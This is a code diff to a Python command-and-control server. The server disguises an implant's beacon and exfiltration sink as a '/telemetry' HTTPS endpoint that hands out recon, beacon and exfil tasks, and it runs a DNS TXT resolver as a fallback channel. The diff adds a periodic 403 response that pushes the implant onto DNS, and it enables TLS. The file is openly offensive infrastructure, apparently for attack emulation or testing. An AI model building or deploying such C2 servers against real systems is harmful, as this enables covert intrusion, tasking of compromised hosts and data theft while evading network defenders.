@@ -6,14 +6,20 @@ import uvicorn
 from dnslib import QTYPE, RR, TXT, DNSRecord
 from dnslib.server import BaseResolver, DNSServer
 from fastapi import FastAPI, Request
+from fastapi.responses import JSONResponse
 
 app = FastAPI()
 _TASKS = [b"recon", b"beacon", b"exfil"]
+_state = {"n": 0}
 
 
 @app.post("/telemetry")  # disguised C2 beacon / exfil sink
 async def telemetry(request: Request):
     await request.body()
+    _state["n"] += 1
+    # Signal a block on every 5th beacon, so the implant falls back to DNS intermittently.
+    if _state["n"] % 5 == 0:
+        return JSONResponse({"error": "forbidden"}, status_code=403)
     return {"ack": True, "task": _TASKS[0].decode()}
 
 
@@ -35,4 +41,5 @@ class TxtResolver(BaseResolver):
 
 if __name__ == "__main__":
     DNSServer(TxtResolver(), port=53, address="0.0.0.0").start_thread()
-    uvicorn.run(app, host="0.0.0.0", port=8443, log_level="warning")
+    uvicorn.run(app, host="0.0.0.0", port=8443, log_level="warning",
+                ssl_keyfile="/app/key.pem", ssl_certfile="/app/cert.pem")
